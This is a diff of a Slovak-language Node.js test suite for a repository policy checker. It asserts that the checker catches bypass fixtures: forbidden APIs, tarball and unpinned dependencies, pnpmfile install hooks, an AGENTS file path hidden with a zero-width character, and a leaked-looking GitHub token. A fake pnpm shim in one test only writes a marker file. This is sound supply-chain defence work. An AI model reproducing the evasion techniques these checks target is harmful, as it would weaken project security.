+        /obchadzka-pp\.ts:\d+: zakázané API/,
+        /obchadzka-mm\.ts:\d+: zakázané API/,
+        /obchadzka-default\.ts:\d+: zakázané API/,
+        /obchadzka-escape\.ts:\d+: zakázané API/,
+        ...[1, 2, 3, 4, 5, 6].map((n) => new RegExp(`obchadzka-r3-${n}\\.ts:(?:\\d+: zakázané API| kód sa nedá rozložiť)`)),
         /obchadzka-r3-7\.cjs: kód sa nedá rozložiť – komentár HTML/,
         ...['8.ts', '9.ts', '10.ts', '11.ts', '12.ts', '13.cjs', '14.cjs'].map((n) => new RegExp(`obchadzka-r3-${n.replace('.', '\\.')}: kód sa nedá rozložiť – nejasné`)),
-        /obchadzka-r3-15\.ts: zakázané API/,
+        /obchadzka-r3-15\.ts:\d+: zakázané API/,
+        /- package\.json(?: \(pracovná kópia\))?: závislosť „wrangler“ musí mať presnú verziu z registra/,
+        /pnpm-lock\.yaml \(pracovná kópia\):\d+: tarball: .* je zakázaný/,
+        /packages\/jadro\/tsconfig\.json \(pracovná kópia\): compilerOptions\.lib: balík jadro pozná len ECMAScript/,
+        /\.github\/dependabot\.yml \(pracovná kópia\):\d+: „ +interval: daily“ sa líši/,
+        /packages\/jadro\/pnpm-workspace\.yaml: zakázaná cesta – pnpm-workspace\.yaml smie byť len v koreni/,
+        /packages\/zly\/package\.yaml: zakázaná cesta – manifest balíka/,
+        /packages\/zly: chýba package\.json/,
+        /site\/_redirects: zakázaný súbor/,
+        /docs\/AGENTS\\u\{200c\}\.md: zakázaná cesta – v ceste smú byť len viditeľné znaky ASCII/,
+        /docs\/poznamka\.md:2: vyzerá ako tajomstvo \(token GitHubu\)/,
+        /packages\/tlac\/src\/kes\.ts: cache „prometeum-tlac-…“ smie použiť len verejný Worker/,
+        /packages\/jadro\/src\/prezyvka\.ts:1: zakázané API – innerHTML/,
       ]) {
         assert.match(bad.stderr, pattern);
       }
       assert.doesNotMatch(bad.stderr, /verejna\/wrangler\.jsonc \(pracovná kópia\)/);
+      // Hodnota tajomstva sa do verejného záznamu CI nikdy nevypíše. / The secret itself is never printed.
+      assert.ok(!bad.stderr.includes('a1B2a1B2'));
       assert.doesNotMatch(bad.stderr, /packages\/(?:laboratorium|dizajn)\/package\.json: skript/);
+    } finally {
+      await rm(tmp, { recursive: true, force: true });
+    }
+  });
+
+  // --staticke beží v CI pred pnpm/action-setup; cudzí packageManager (K3-N5) by pnpm stiahol a spustil hneď pri štarte.
+  // Falošné pnpm v PATH zapíše značku, keď ho niekto zavolá. / A fake pnpm on PATH leaves a marker when started.
+  it('--staticke pnpm nespustí a statická chyba skončí skôr než pnpm', { timeout: 120_000 }, async () => {
+    const tmp = await mkdtemp(join(tmpdir(), 'prometeum-staticke-'));
+    const repo = join(tmp, 'repo');
+    const znacka = join(tmp, 'ZNACKA.txt');
+    const env = Object.fromEntries(Object.entries(process.env).filter(([k]) => !k.startsWith('GIT_')));
+    env.PATH = `${join(tmp, 'bin')}:${env.PATH}`;
+    const run = (...args) => spawnSync(process.execPath, [join(repo, 'scripts', 'check-policy.mjs'), ...args], { cwd: repo, env, encoding: 'utf8' });
+    const bezalo = () => readFile(znacka, 'utf8').then(() => true, () => false);
+    try {
+      await mkdir(join(tmp, 'bin'));
+      await writeFile(join(tmp, 'bin', 'pnpm'), `#!/bin/sh\necho bezal >> '${znacka}'\necho '{}'\n`, { mode: 0o755 });
+      for (const f of execFileSync('git', ['ls-files', '-z'], { cwd: root, env, encoding: 'utf8' }).split('\0').filter(Boolean)) {
+        await mkdir(dirname(join(repo, f)), { recursive: true });
+        await copyFile(join(root, f), join(repo, f));
+      }
+      execFileSync('git', ['init', '-q'], { cwd: repo, env });
+      execFileSync('git', ['add', '-A'], { cwd: repo, env });
+      const staticka = run('--staticke');
+      assert.equal(staticka.status, 0, staticka.stderr);
+      assert.match(staticka.stdout, /pnpm sa nespustil/);
+      assert.equal(await bezalo(), false);
+
+      const manifest = await readFile(join(repo, 'package.json'), 'utf8');
+      await writeFile(join(repo, 'package.json'), replace(manifest, 'pnpm@12.23.0', 'pnpm@9.0.0'));
+      for (const args of [['--staticke'], []]) {
+        const zla = run(...args);
+        assert.equal(zla.status, 1, zla.stdout);
+        assert.match(zla.stderr, /package\.json \(pracovná kópia\): packageManager musí byť presne „pnpm@12\.23\.0“/);
+        assert.equal(await bezalo(), false, `pnpm sa spustil: ${args.join(' ')}`);
+      }
+
+      // Bez voľby a bez chyby sa pnpm naozaj volá – značka teda niečo meria. / The full run does start pnpm.
+      await writeFile(join(repo, 'package.json'), manifest);
+      const cela = run();
+      assert.equal(await bezalo(), true);
+      assert.match(cela.stderr, /pnpm: ignoreScripts je „undefined“/);
     } finally {
       await rm(tmp, { recursive: true, force: true });
     }
@@ -754,7 +1074,7 @@ describe('scripts/check-policy.mjs volá nové kontroly / wiring', () => {
       }
       git('init', '-q');
       const variants = [
-        ['pnpmfile v koreni', async () => writeFile(join(tmp, '.pnpmfile.cjs'), hak), /\.pnpmfile\.cjs: súbory pnpmfile sú zakázané/],
+        ['pnpmfile v koreni', async () => writeFile(join(tmp, '.pnpmfile.cjs'), hak), /\.pnpmfile\.cjs: zakázaná cesta – súbory pnpmfile sú zakázané/],
         ['pnpmfile: v pnpm-workspace.yaml', async () => {
           await writeFile(join(tmp, 'scripts', 'haky.cjs'), hak);
           await writeFile(join(tmp, 'pnpm-workspace.yaml'), `${workspace}pnpmfile: scripts/haky.cjs\n`);
